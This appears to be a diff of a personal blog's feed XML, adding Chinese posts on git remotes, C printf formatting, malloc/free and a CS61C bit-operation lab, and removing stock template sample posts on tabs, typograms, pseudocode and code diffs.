+</code></pre></div></div> <p>表示将该分支合并到当前分支中</p> <p>这其中可能会产生冲突，</p> <h3 id="25-远程仓库管理">2.5 远程仓库管理</h3> <h4 id="克隆仓库">克隆仓库</h4> <p>当需要使用远程仓库的时候需要克隆仓库，这里的远程仓库地址未必是一个url也可以是在同一文件系统下的另一个目录</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git clone &lt;repo&gt; <span class="o">[</span>your_repo_name]
+</code></pre></div></div> <p>通过以上能够克隆一个完整仓库到指定目录下，需要注意在克隆时路径下不能有相同文件名的目录。</p> <p>如果仓库是克隆的，那该仓库会有一个默认<code class="language-plaintext highlighter-rouge">origin</code>的远程仓库地址</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git remote
+</code></pre></div></div> <p>上述命令可以查看本仓库的远程仓库</p> <p><strong>tldr</strong></p> <ul> <li>使用<code class="language-plaintext highlighter-rouge">git remote show &lt;name&gt;</code> 查看远程仓库的完整信息</li> <li>使用<code class="language-plaintext highlighter-rouge">git remote get-url &lt;name&gt; </code> 可以查看指定远程仓库的url</li> <li>使用<code class="language-plaintext highlighter-rouge">git remote set-url &lt;name&gt; &lt;url&gt;</code> 可以为添加指定远程仓库的url</li> </ul> <h4 id="远程拉取">远程拉取</h4> <p>当远程仓库更新后，我们也要积极更新本地仓库以保证和远程同步</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git fetch &lt;remote&gt;
+</code></pre></div></div> <p>该操作并不会将远程仓库更新的代码自动合并到当前分支中，而是将远程仓库中的分支作为一个本地分支存储，需要手动将远程分支合并到当前分支中（具体操作同<strong>合并分支</strong>）</p> <p>也可以使用 <code class="language-plaintext highlighter-rouge">git pull</code> 能够将上述操作同时执行，拉取并合并。</p> <h4 id="远程推送">远程推送</h4> <p>当需要将本地提交的代码推送到远程仓库中时需要使用以下：</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git push &lt;remote&gt; &lt;branch&gt;
+</code></pre></div></div> <p>该指令将本地的指定分支推送到远程仓库中</p>]]></content><author><name></name></author><category term="git"/><category term="utils"/><summary type="html"><![CDATA[Git是一个免费的开源分布式版本控制系统，旨在以快速和高效的方式处理项目的所有内容。]]></summary></entry><entry><title type="html">C语言格式化输出问题</title><link href="https://lcjd99.github.io/blog/2024/c-format-output/" rel="alternate" type="text/html" title="C语言格式化输出问题"/><published>2024-04-04T22:51:47+00:00</published><updated>2024-04-04T22:51:47+00:00</updated><id>https://lcjd99.github.io/blog/2024/c-format-output</id><content type="html" xml:base="https://lcjd99.github.io/blog/2024/c-format-output/"><![CDATA[<p>在日常使用中C语言时，对于命令行工具输出格式化控制非常重要，虽然每天都在用<code class="language-plaintext highlighter-rouge">printf</code>但是对其具体的使用还是很容易忘记，于是做如下总结</p> <p>在 C 语言中，格式化打印主要通过 <code class="language-plaintext highlighter-rouge">printf</code>、<code class="language-plaintext highlighter-rouge">sprintf</code>、<code class="language-plaintext highlighter-rouge">snprintf</code>、<code class="language-plaintext highlighter-rouge">fprintf</code> 等函数实现，它们都使用格式字符串来指定输出数据的类型和格式。格式字符串由普通字符和格式指定符组成，格式指定符用来指定随后参数的打印方式。</p> <h3 id="常用的格式指定符">常用的格式指定符：</h3> <ul> <li><code class="language-plaintext highlighter-rouge">%d</code>：输出有符号十进制整数。</li> <li><code class="language-plaintext highlighter-rouge">%u</code>：输出无符号十进制整数。</li> <li><code class="language-plaintext highlighter-rouge">%x</code> 或 <code class="language-plaintext highlighter-rouge">%X</code>：输出十六进制整数，<code class="language-plaintext highlighter-rouge">%x</code> 输出小写字母，<code class="language-plaintext highlighter-rouge">%X</code> 输出大写字母。</li> <li><code class="language-plaintext highlighter-rouge">%o</code>：输出八进制整数。</li> <li><code class="language-plaintext highlighter-rouge">%f</code>：输出浮点数。</li> <li><code class="language-plaintext highlighter-rouge">%e</code> 或 <code class="language-plaintext highlighter-rouge">%E</code>：输出指数形式的浮点数，<code class="language-plaintext highlighter-rouge">%e</code> 使用小写 <code class="language-plaintext highlighter-rouge">e</code>，<code class="language-plaintext highlighter-rouge">%E</code> 使用大写 <code class="language-plaintext highlighter-rouge">E</code>。</li> <li><code class="language-plaintext highlighter-rouge">%g</code> 或 <code class="language-plaintext highlighter-rouge">%G</code>：输出浮点数，自动选择 <code class="language-plaintext highlighter-rouge">%f</code> 或 <code class="language-plaintext highlighter-rouge">%e</code>/%<code class="language-plaintext highlighter-rouge">E</code> 的格式，取决于数值的大小。</li> <li><code class="language-plaintext highlighter-rouge">%c</code>：输出单个字符。</li> <li><code class="language-plaintext highlighter-rouge">%s</code>：输出字符串。</li> <li><code class="language-plaintext highlighter-rouge">%p</code>：输出指针的值（十六进制表示）。</li> <li><code class="language-plaintext highlighter-rouge">%%</code>：输出一个百分号 <code class="language-plaintext highlighter-rouge">%</code>。</li> </ul> <p>除了上述基本的格式指定符，还可以在 <code class="language-plaintext highlighter-rouge">%</code> 和格式字符之间插入一些标志、宽度、精度等修饰符：</p> <h3 id="标志方式">标志方式</h3> <ul> <li><code class="language-plaintext highlighter-rouge">标志</code>： <ul> <li><code class="language-plaintext highlighter-rouge">-</code>：左对齐输出。</li> <li><code class="language-plaintext highlighter-rouge">+</code>：输出数值的正负号。</li> <li>` `（空格）：如果第一个字符不是正负号，则在该字符前添加一个空格。</li> <li><code class="language-plaintext highlighter-rouge">#</code>：对于 <code class="language-plaintext highlighter-rouge">%o</code>、<code class="language-plaintext highlighter-rouge">%x</code>、<code class="language-plaintext highlighter-rouge">%X</code>，添加前缀 <code class="language-plaintext highlighter-rouge">0</code>、<code class="language-plaintext highlighter-rouge">0x</code>、<code class="language-plaintext highlighter-rouge">0X</code>；对于 <code class="language-plaintext highlighter-rouge">%f</code>、<code class="language-plaintext highlighter-rouge">%e</code>、<code class="language-plaintext highlighter-rouge">%E</code>，强制显示小数点；对于 <code class="language-plaintext highlighter-rouge">%g</code>、<code class="language-plaintext highlighter-rouge">%G</code>，防止尾部零被删除。</li> <li><code class="language-plaintext highlighter-rouge">0</code>：用零填充空位。</li> </ul> </li> </ul> <h3 id="宽度和精度">宽度和精度</h3> <ul> <li> <p><code class="language-plaintext highlighter-rouge">宽度</code>：指定输出字段的最小宽度。如果输出小于这个宽度，会在左边或右边填充空格或零（取决于是否使用了 <code class="language-plaintext highlighter-rouge">-</code> 或 <code class="language-plaintext highlighter-rouge">0</code> 标志）。</p> </li> <li> <p><code class="language-plaintext highlighter-rouge">精度</code>：</p> <ul> <li>对于 <code class="language-plaintext highlighter-rouge">%f</code>、<code class="language-plaintext highlighter-rouge">%e</code>、<code class="language-plaintext highlighter-rouge">%E</code>，精度表示小数点后的数字位数。</li> <li>对于 <code class="language-plaintext highlighter-rouge">%g</code>、<code class="language-plaintext highlighter-rouge">%G</code>，精度表示有效数字的最大位数。</li> <li>对于 <code class="language-plaintext highlighter-rouge">%s</code>，精度表示输出字符串的最大长度。</li> <li>对于整数类型，精度表示最小数字位数，不足部分会填充零。</li> </ul> </li> </ul> <h3 id="例子">例子</h3> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="cp">#include</span> <span class="cpf">&lt;stdio.h&gt;</span><span class="cp">
+</span>
+<span class="kt">int</span> <span class="nf">main</span><span class="p">()</span> <span class="p">{</span>
+    <span class="kt">int</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">42</span><span class="p">;</span>
+    <span class="kt">float</span> <span class="n">f</span> <span class="o">=</span> <span class="mi">3</span><span class="p">.</span><span class="mi">14159</span><span class="p">;</span>
+    <span class="kt">char</span> <span class="n">s</span><span class="p">[]</span> <span class="o">=</span> <span class="s">"Hello, World!"</span><span class="p">;</span>
 
-Content 2
+    <span class="n">printf</span><span class="p">(</span><span class="s">"Integer: %d</span><span class="se">\n</span><span class="s">"</span><span class="p">,</span> <span class="n">i</span><span class="p">);</span>            <span class="c1">// 基本整型输出</span>
+    <span class="n">printf</span><span class="p">(</span><span class="s">"Integer with width: %10d</span><span class="se">\n</span><span class="s">"</span><span class="p">,</span> <span class="n">i</span><span class="p">);</span> <span class="c1">// 宽度为10，右对齐</span>
+    <span class="n">printf</span><span class="p">(</span><span class="s">"Integer with width and zero padding: %010d</span><span class="se">\n</span><span class="s">"</span><span class="p">,</span> <span class="n">i</span><span class="p">);</span> <span class="c1">// 宽度为10，用零填充</span>
+    <span class="n">printf</span><span class="p">(</span><span class="s">"Float: %f</span><span class="se">\n</span><span class="s">"</span><span class="p">,</span> <span class="n">f</span><span class="p">);</span>              <span class="c1">// 基本浮点数输出</span>
+    <span class="n">printf</span><span class="p">(</span><span class="s">"Float with precision: %.2f</span><span class="se">\n</span><span class="s">"</span><span class="p">,</span> <span class="n">f</span><span class="p">);</span> <span class="c1">// 保留两位小数</span>
+    <span class="n">printf</span><span class="p">(</span><span class="s">"String: %s</span><span class="se">\n</span><span class="s">"</span><span class="p">,</span> <span class="n">s</span><span class="p">);</span>             <span class="c1">// 字符串输出</span>
+    <span class="n">printf</span><span class="p">(</span><span class="s">"String with precision: %.5s</span><span class="se">\n</span><span class="s">"</span><span class="p">,</span> <span class="n">s</span><span class="p">);</span> <span class="c1">// 只输出字符串的前5个字符</span>
 
-<span class="cp">{%</span><span class="w"> </span><span class="nt">endtab</span><span class="w"> </span><span class="cp">%}</span>
+    <span class="k">return</span> <span class="mi">0</span><span class="p">;</span>
+<span class="p">}</span>
 
-<span class="cp">{%</span><span class="w"> </span><span class="nt">endtabs</span><span class="w"> </span><span class="cp">%}</span>
-</code></pre></div></div> <p>With this you can generate visualizations like:</p> <ul id="log" class="tab" data-tab="4c0f4f62-60a1-48ba-ab47-7e2ee6da80c2" data-name="log"> <li class="active" id="log-php"> <a href="#">php </a> </li> <li id="log-js"> <a href="#">js </a> </li> <li id="log-ruby"> <a href="#">ruby </a> </li> </ul> <ul class="tab-content" id="4c0f4f62-60a1-48ba-ab47-7e2ee6da80c2" data-name="log"> <li class="active"> <div class="language-php highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">var_dump</span><span class="p">(</span><span class="s1">'hello'</span><span class="p">);</span>
-</code></pre></div></div> </li> <li> <div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nx">console</span><span class="p">.</span><span class="nf">log</span><span class="p">(</span><span class="dl">"</span><span class="s2">hello</span><span class="dl">"</span><span class="p">);</span>
-</code></pre></div></div> </li> <li> <div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nx">pputs</span> <span class="dl">'</span><span class="s1">hello</span><span class="dl">'</span>
-</code></pre></div></div> </li> </ul> <h2 id="another-example">Another example</h2> <ul id="data-struct" class="tab" data-tab="87a3f9a5-65aa-4b44-a873-f2185c2bf0f1" data-name="data-struct"> <li class="active" id="data-struct-yaml"> <a href="#">yaml </a> </li> <li id="data-struct-json"> <a href="#">json </a> </li> </ul> <ul class="tab-content" id="87a3f9a5-65aa-4b44-a873-f2185c2bf0f1" data-name="data-struct"> <li class="active"> <div class="language-yaml highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="na">hello</span><span class="pi">:</span>
-  <span class="pi">-</span> <span class="s2">"</span><span class="s">whatsup"</span>
-  <span class="pi">-</span> <span class="s2">"</span><span class="s">hi"</span>
-</code></pre></div></div> </li> <li> <div class="language-json highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="p">{</span><span class="w">
-  </span><span class="nl">"hello"</span><span class="p">:</span><span class="w"> </span><span class="p">[</span><span class="s2">"whatsup"</span><span class="p">,</span><span class="w"> </span><span class="s2">"hi"</span><span class="p">]</span><span class="w">
-</span><span class="p">}</span><span class="w">
-</span></code></pre></div></div> </li> </ul> <h2 id="tabs-for-something-else">Tabs for something else</h2> <ul id="something-else" class="tab" data-tab="57d5deb6-63c6-4b9c-94d4-0ae44c9300f0" data-name="something-else"> <li class="active" id="something-else-text"> <a href="#">text </a> </li> <li id="something-else-quote"> <a href="#">quote </a> </li> <li id="something-else-list"> <a href="#">list </a> </li> </ul> <ul class="tab-content" id="57d5deb6-63c6-4b9c-94d4-0ae44c9300f0" data-name="something-else"> <li class="active"> <p>Regular text</p> </li> <li> <blockquote> <p>A quote</p> </blockquote> </li> <li> <p>Hipster list</p> <ul> <li>brunch</li> <li>fixie</li> <li>raybans</li> <li>messenger bag</li> </ul> </li> </ul>]]></content><author><name></name></author><category term="sample-posts"/><category term="formatting"/><category term="code"/><summary type="html"><![CDATA[this is what included tabs in a post could look like]]></summary></entry><entry><title type="html">a post with typograms</title><link href="https://lcjd99.github.io/blog/2024/typograms/" rel="alternate" type="text/html" title="a post with typograms"/><published>2024-04-29T23:36:10+00:00</published><updated>2024-04-29T23:36:10+00:00</updated><id>https://lcjd99.github.io/blog/2024/typograms</id><content type="html" xml:base="https://lcjd99.github.io/blog/2024/typograms/"><![CDATA[<p>This is an example post with some <a href="https://github.com/google/typograms/">typograms</a> code.</p> <div class="language-markdown highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="p">```</span><span class="nl">typograms
-</span><span class="sb">+----+
-|    |---&gt; My first diagram!
-+----+</span>
-<span class="p">```</span>
-</code></pre></div></div> <p>Which generates:</p> <pre><code class="language-typograms">+----+
-|    |---&gt; My first diagram!
-+----+
-</code></pre> <p>Another example:</p> <div class="language-markdown highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="p">```</span><span class="nl">typograms
-</span><span class="sb">.------------------------.
-|.----------------------.|
-||"https://example.com" ||
-|'----------------------'|
-| ______________________ |
-||                      ||
-||   Welcome!           ||
-||                      ||
-||                      ||
-||  .----------------.  ||
-||  | username       |  ||
-||  '----------------'  ||
-||  .----------------.  ||
-||  |"*******"       |  ||
-||  '----------------'  ||
-||                      ||
-||  .----------------.  ||
-||  |   "Sign-up"    |  ||
-||  '----------------'  ||
-||                      ||
-|+----------------------+|
-.------------------------.</span>
-<span class="p">```</span>
-</code></pre></div></div> <p>which generates:</p> <pre><code class="language-typograms">.------------------------.
-|.----------------------.|
-||"https://example.com" ||
-|'----------------------'|
-| ______________________ |
-||                      ||
-||   Welcome!           ||
-||                      ||
-||                      ||
-||  .----------------.  ||
-||  | username       |  ||
-||  '----------------'  ||
-||  .----------------.  ||
-||  |"*******"       |  ||
-||  '----------------'  ||
-||                      ||
-||  .----------------.  ||
-||  |   "Sign-up"    |  ||
-||  '----------------'  ||
-||                      ||
-|+----------------------+|
-.------------------------.
-</code></pre> <p>For more examples, check out the <a href="https://google.github.io/typograms/#examples">typograms documentation</a>.</p>]]></content><author><name></name></author><category term="sample-posts"/><category term="formatting"/><category term="diagrams"/><summary type="html"><![CDATA[this is what included typograms code could look like]]></summary></entry><entry><title type="html">a post that can be cited</title><link href="https://lcjd99.github.io/blog/2024/post-citation/" rel="alternate" type="text/html" title="a post that can be cited"/><published>2024-04-28T15:06:00+00:00</published><updated>2024-04-28T15:06:00+00:00</updated><id>https://lcjd99.github.io/blog/2024/post-citation</id><content type="html" xml:base="https://lcjd99.github.io/blog/2024/post-citation/"><![CDATA[<p>This is an example post that can be cited. The content of the post ends here, while the citation information is automatically provided below. The only thing needed is for you to set the <code class="language-plaintext highlighter-rouge">citation</code> key in the front matter to <code class="language-plaintext highlighter-rouge">true</code>.</p>]]></content><author><name></name></author><category term="sample-posts"/><category term="formatting"/><category term="citation"/><summary type="html"><![CDATA[this is what a post that can be cited looks like]]></summary></entry><entry><title type="html">a post with pseudo code</title><link href="https://lcjd99.github.io/blog/2024/pseudocode/" rel="alternate" type="text/html" title="a post with pseudo code"/><published>2024-04-15T00:01:00+00:00</published><updated>2024-04-15T00:01:00+00:00</updated><id>https://lcjd99.github.io/blog/2024/pseudocode</id><content type="html" xml:base="https://lcjd99.github.io/blog/2024/pseudocode/"><![CDATA[<p>This is an example post with some pseudo code rendered by <a href="https://github.com/SaswatPadhi/pseudocode.js">pseudocode</a>. The example presented here is the same as the one in the <a href="https://saswat.padhi.me/pseudocode.js/">pseudocode.js</a> documentation, with only one simple but important change: everytime you would use <code class="language-plaintext highlighter-rouge">$</code>, you should use <code class="language-plaintext highlighter-rouge">$$</code> instead. Also, note that the <code class="language-plaintext highlighter-rouge">pseudocode</code> key in the front matter is set to <code class="language-plaintext highlighter-rouge">true</code> to enable the rendering of pseudo code. As an example, using this code:</p> <div class="language-markdown highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="p">```</span><span class="nl">pseudocode
-</span><span class="sb">% This quicksort algorithm is extracted from Chapter 7, Introduction to Algorithms (3rd edition)
-\begin{algorithm}
-\caption{Quicksort}
-\begin{algorithmic}
-\PROCEDURE{Quicksort}{$$A, p, r$$}
-    \IF{$$p &lt; r$$}
-        \STATE $$q = $$ \CALL{Partition}{$$A, p, r$$}
-        \STATE \CALL{Quicksort}{$$A, p, q - 1$$}
-        \STATE \CALL{Quicksort}{$$A, q + 1, r$$}
-    \ENDIF
-\ENDPROCEDURE
-\PROCEDURE{Partition}{$$A, p, r$$}
-    \STATE $$x = A[r]$$
-    \STATE $$i = p - 1$$
-    \FOR{$$j = p$$ \TO $$r - 1$$}
-        \IF{$$A[j] &lt; x$$}
-            \STATE $$i = i + 1$$
-            \STATE exchange
-            $$A[i]$$ with $$A[j]$$
-        \ENDIF
-        \STATE exchange $$A[i]$$ with $$A[r]$$
-    \ENDFOR
-\ENDPROCEDURE
-\end{algorithmic}
-\end{algorithm}</span>
-<span class="p">```</span>
-</code></pre></div></div> <p>Generates:</p> <pre><code class="language-pseudocode">% This quicksort algorithm is extracted from Chapter 7, Introduction to Algorithms (3rd edition)
-\begin{algorithm}
-\caption{Quicksort}
-\begin{algorithmic}
-\PROCEDURE{Quicksort}{$$A, p, r$$}
-    \IF{$$p &lt; r$$}
-        \STATE $$q = $$ \CALL{Partition}{$$A, p, r$$}
-        \STATE \CALL{Quicksort}{$$A, p, q - 1$$}
-        \STATE \CALL{Quicksort}{$$A, q + 1, r$$}
-    \ENDIF
-\ENDPROCEDURE
-\PROCEDURE{Partition}{$$A, p, r$$}
-    \STATE $$x = A[r]$$
-    \STATE $$i = p - 1$$
-    \FOR{$$j = p$$ \TO $$r - 1$$}
-        \IF{$$A[j] &lt; x$$}
-            \STATE $$i = i + 1$$
-            \STATE exchange
-            $$A[i]$$ with $$A[j]$$
-        \ENDIF
-        \STATE exchange $$A[i]$$ with $$A[r]$$
-    \ENDFOR
-\ENDPROCEDURE
-\end{algorithmic}
-\end{algorithm}
-</code></pre>]]></content><author><name></name></author><category term="sample-posts"/><category term="formatting"/><category term="code"/><summary type="html"><![CDATA[this is what included pseudo code could look like]]></summary></entry><entry><title type="html">a post with code diff</title><link href="https://lcjd99.github.io/blog/2024/code-diff/" rel="alternate" type="text/html" title="a post with code diff"/><published>2024-01-27T19:22:00+00:00</published><updated>2024-01-27T19:22:00+00:00</updated><id>https://lcjd99.github.io/blog/2024/code-diff</id><content type="html" xml:base="https://lcjd99.github.io/blog/2024/code-diff/"><![CDATA[<p>You can display diff code by using the regular markdown syntax:</p> <div class="language-markdown highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="p">```</span><span class="nl">diff
-</span><span class="gh">diff --git a/sample.js b/sample.js
-index 0000001..0ddf2ba
-</span><span class="gd">--- a/sample.js
-</span><span class="gi">+++ b/sample.js
-</span><span class="p">@@ -1 +1 @@</span>
-<span class="gd">-console.log("Hello World!")
-</span><span class="gi">+console.log("Hello from Diff2Html!")</span>
-<span class="p">```</span>
-</code></pre></div></div> <p>Which generates:</p> <div class="language-diff highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="gh">diff --git a/sample.js b/sample.js
-index 0000001..0ddf2ba
-</span><span class="gd">--- a/sample.js
-</span><span class="gi">+++ b/sample.js
-</span><span class="p">@@ -1 +1 @@</span>
-<span class="gd">-console.log("Hello World!")
-</span><span class="gi">+console.log("Hello from Diff2Html!")
-</span></code></pre></div></div> <p>But this is difficult to read, specially if you have a large diff. You can use <a href="https://diff2html.xyz/">diff2html</a> to display a more readable version of the diff. For this, just use <code class="language-plaintext highlighter-rouge">diff2html</code> instead of <code class="language-plaintext highlighter-rouge">diff</code> for the code block language:</p> <div class="language-markdown highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="p">```</span><span class="nl">diff2html
-</span><span class="sb">diff --git a/sample.js b/sample.js
-index 0000001..0ddf2ba
---- a/sample.js
-+++ b/sample.js
-@@ -1 +1 @@
--console.log("Hello World!")
-+console.log("Hello from Diff2Html!")</span>
-<span class="p">```</span>
-</code></pre></div></div> <p>If we use a longer example, for example <a href="https://github.com/rtfpessoa/diff2html/commit/c2c253d3e3f8b8b267f551e659f72b44ca2ac927">this commit from diff2html</a>, it will generate the following output:</p> <pre><code class="language-diff2html">From 2aaae31cc2a37bfff83430c2c914b140bee59b6a Mon Sep 17 00:00:00 2001
-From: Rodrigo Fernandes &lt;rtfrodrigo@gmail.com&gt;
-Date: Sun, 9 Oct 2016 16:41:54 +0100
-Subject: [PATCH 1/2] Initial template override support
+</code></pre></div></div> <h3 id="注意事项">注意事项</h3> <ul> <li>确保格式指定符与提供的参数类型相匹配，否则可能会导致未定义的行为。</li> <li>使用 <code class="language-plaintext highlighter-rouge">%s</code> 输出字符串时，确保字符串以 null 结尾，否则可能会读取到不确定的数据。</li> <li>使用 <code class="language-plaintext highlighter-rouge">%</code> 打印百分号时，需要写成 <code class="language-plaintext highlighter-rouge">%%</code>。</li> <li>注意 <code class="language-plaintext highlighter-rouge">printf</code> 家族函数的安全性问题，如缓冲区溢出。建议使用 <code class="language-plaintext highlighter-rouge">snprintf</code> 或 <code class="language-plaintext highlighter-rouge">fgets/fputs</code> 来避免这类问题。</li> </ul>]]></content><author><name></name></author><category term="others"/><category term="C"/><summary type="html"><![CDATA[在日常使用中C语言时，对于命令行工具输出格式化控制非常重要，虽然每天都在用printf但是对其具体的使用还是很容易忘记，于是做如下总结]]></summary></entry><entry><title type="html">重新学习C语言内存管理</title><link href="https://lcjd99.github.io/blog/2024/c-memory-management/" rel="alternate" type="text/html" title="重新学习C语言内存管理"/><published>2024-04-03T22:50:47+00:00</published><updated>2024-04-03T22:50:47+00:00</updated><id>https://lcjd99.github.io/blog/2024/c-memory-management</id><content type="html" xml:base="https://lcjd99.github.io/blog/2024/c-memory-management/"><![CDATA[<h2 id="前言">前言</h2> <p>在学习完操作系统<strong>MIT6.828</strong>后重新学习C语言的内存管理问题。</p> <h2 id="关于标准库-malloc-和-free">关于标准库 malloc 和 free</h2> <p>在C标准库中对内存的管理是通过为每个空闲内存提供一个小的数据结构来管理的，大致的伪代码如下</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">struct</span> <span class="n">block</span> <span class="p">{</span>
+  <span class="kt">int</span> <span class="n">size</span><span class="p">;</span>  <span class="c1">//内存块的大小</span>
+  <span class="k">struct</span> <span class="n">block</span><span class="o">*</span> <span class="n">next</span><span class="p">;</span> <span class="c1">//下一个内存块的指针</span>
+<span class="p">}</span>
+</code></pre></div></div> <p>也就是说这是一个记录空闲空间的循环链表(自己实现的<em>JOS</em>实际上也是这样管理内存)。</p> <h3 id="malloc-的过程">malloc 的过程</h3> <p><code class="language-plaintext highlighter-rouge">malloc</code> 会根据申请内存的大小，在其中找到一个足够大的块，将这个块移出链表，并将指针返回。如果没有足够大的块，就会像操作系统申请空间，如果仍然无法满足会返回分配失败</p> <p>在malloc的过程中还存在多个块满足条件如何选择的问题，此时会涉及到三种策略：</p> <ol> <li>best-fit ： 分配大小最合适的块</li> <li>firtst-fit ： 分配最先找到的满足条件的块</li> <li>next-fit ： 在每次遍历过程中记录位置，分配记录位置后下一个满足的块</li> </ol> <h3 id="free-的过程">free 的过程</h3> <p><code class="language-plaintext highlighter-rouge">free</code> 会将参数中指定的内存块加入到空闲块链表中，同时检查临近(物理空间)的块是否空闲，如果空闲会合并为一个更大的块。</p> <h3 id="使用时注意">使用时注意</h3> <ul> <li><code class="language-plaintext highlighter-rouge">malloc</code> 二维数组的时候首先分配一维的指针，在循环分配空间，不能分配连续的空间</li> </ul>]]></content><author><name></name></author><category term="others"/><category term="C"/><summary type="html"><![CDATA[前言]]></summary></entry><entry><title type="html">SEUForum 技术栈</title><link href="https://lcjd99.github.io/blog/2024/seuforum-technology-stack/" rel="alternate" type="text/html" title="SEUForum 技术栈"/><published>2024-04-02T23:52:47+00:00</published><updated>2024-04-02T23:52:47+00:00</updated><id>https://lcjd99.github.io/blog/2024/seuforum-technology-stack</id><content type="html" xml:base="https://lcjd99.github.io/blog/2024/seuforum-technology-stack/"><![CDATA[<p>本项目全栈使用 JavaScript 实现</p>]]></content><author><name></name></author><category term="Project"/><category term="JavaScript"/><summary type="html"><![CDATA[本项目全栈使用 JavaScript 实现]]></summary></entry><entry><title type="html">【CS61C】Lab2 实验解析</title><link href="https://lcjd99.github.io/blog/2024/cs61c-lab2/" rel="alternate" type="text/html" title="【CS61C】Lab2 实验解析"/><published>2024-03-04T22:51:47+00:00</published><updated>2024-03-04T22:51:47+00:00</updated><id>https://lcjd99.github.io/blog/2024/cs61c-lab2</id><content type="html" xml:base="https://lcjd99.github.io/blog/2024/cs61c-lab2/"><![CDATA[<h3 id="前言">前言</h3> <p>本人学习的是 <em>2020 fall</em>版的<a href="https://inst.eecs.berkeley.edu/~cs61c/fa20/">CS61C</a>，本文将对Lab2解题思路做大致介绍，具体代码可以参考<a href="https://github.com/LCJD99/cs61c">我的仓库</a></p> <h3 id="解题思路">解题思路</h3> <h4 id="exercise-1-bit-operations">Exercise 1: Bit Operations</h4> <p>三道位运算的题目中值得一说的是第二道，函数接口如下</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1">// Set the nth bit of the value of x to v.</span>
+<span class="c1">// Assume 0 &lt;= n &lt;= 31, and v is 0 or 1</span>
+<span class="kt">void</span> <span class="nf">set_bit</span><span class="p">(</span><span class="kt">unsigned</span> <span class="o">*</span> <span class="n">x</span><span class="p">,</span> <span class="kt">unsigned</span> <span class="n">n</span><span class="p">,</span> <span class="kt">unsigned</span> <span class="n">v</span><span class="p">);</span>
+</code></pre></div></div> <p>题目限制如下</p> <blockquote> <table> <tbody> <tr> <td>You may ONLY use bitwise operations such as and (&amp;), or (</td> <td>), xor (^), not (~), left shifts («), and right shifts (»). You may not use any for/while loops or conditional statements. You also may not use modulo (%), division, addition subtraction, or multiplication for this question.</td> </tr> </tbody> </table> </blockquote> <p>我的解题思路是:</p> <ol> <li>首先分析只有当需要变化的位$x_n$和$n$不同时才会发生改变。</li> <li>需要通过位运算找到<strong>位反转</strong>的方式和<strong>判断不同</strong>的方式</li> <li>位反转：通过<strong>异或</strong>实现</li> <li>判断不同： 通过移位到最低位比较得到</li> </ol> <p>具体代码如下</p> <div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kt">void</span> <span class="nf">set_bit</span><span class="p">(</span><span class="kt">unsigned</span> <span class="o">*</span> <span class="n">x</span><span class="p">,</span> <span class="kt">unsigned</span> <span class="n">n</span><span class="p">,</span> <span class="kt">unsigned</span> <span class="n">v</span><span class="p">)</span> <span class="p">{</span>
+    <span class="kt">unsigned</span> <span class="n">bit</span> <span class="o">=</span> <span class="p">((</span><span class="o">*</span><span class="n">x</span><span class="p">)</span> <span class="o">&gt;&gt;</span> <span class="n">n</span><span class="p">)</span> <span class="o">&amp;</span> <span class="mi">1</span><span class="p">;</span>
+    <span class="p">(</span><span class="o">*</span><span class="n">x</span><span class="p">)</span> <span class="o">^=</span> <span class="p">((</span><span class="n">bit</span> <span class="o">^</span> <span class="n">v</span><span class="p">)</span> <span class="o">&lt;&lt;</span> <span class="n">n</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></div></div>]]></content><author><name></name></author><category term="CS61C"/><category term="C"/><summary type="html"><![CDATA[前言]]></summary></entry><entry><title type="html">CSAPP深入理解计算机系统 Lab4(architecture Lab) 详解</title><link href="https://lcjd99.github.io/blog/2023/csapp-lab4/" rel="alternate" type="text/html" title="CSAPP深入理解计算机系统 Lab4(architecture Lab) 详解"/><published>2023-10-25T22:51:47+00:00</published><updated>2023-10-25T22:51:47+00:00</updated><id>https://lcjd99.github.io/blog/2023/csapp-lab4</id><content type="html" xml:base="https://lcjd99.github.io/blog/2023/csapp-lab4/"><![CDATA[<blockquote> <p>本文以记录个人学习CSAPP的过程，使用blog的方式记录能更专注的思考，不至于走马观花式的做实验。同时我关注的不仅是实验本身还有实验中使用工具的学习。</p> </blockquote> <h2 id="实验说明">实验说明</h2> <p>在官方网站上其实有两个版本的architecture Lab，这里我们使用的是<code class="language-plaintext highlighter-rouge">CSAPP 3e</code>的实验。</p> <p>本实验通过自己动手写汇编代码，自己设计CPU的执行过程，优化执行过程从而对计算机中CPU执行过程和流水线等知识有更深刻的理解，我认为是目前几个实验中最灵活的一个。</p> <p>具体实验环境的搭建在<a href="http://csapp.cs.cmu.edu/3e/archlab.pdf">实验手册</a>中都有讲解，同时还有一个关于<code class="language-plaintext highlighter-rouge">Y86</code>模拟器的使用说明，都在下载的项目目录下有。</p> <p><strong>特别说明：本实验要求使用Y86的汇编语言，需要参考CSAPP第4章的相关内容学习后再动手编写。</strong></p> <h2 id="实验具体流程">实验具体流程</h2> <h3 id="part-a">Part A</h3> <p>根据实验说明，我们需要实现在<code class="language-plaintext highlighter-rouge">example.c</code>中三个函数的<code class="language-plaintext highlighter-rouge">Y86-64</code>版本的汇编代码，在编写汇编代码前，需要简要梳理一下<code class="language-plaintext highlighter-rouge">Y86-64</code>的语法规则，这里建议详细阅读原书的4.1章节，我只对关键部分进行说明：</p> <ol> <li>通用寄存器有15个(没有<code class="language-plaintext 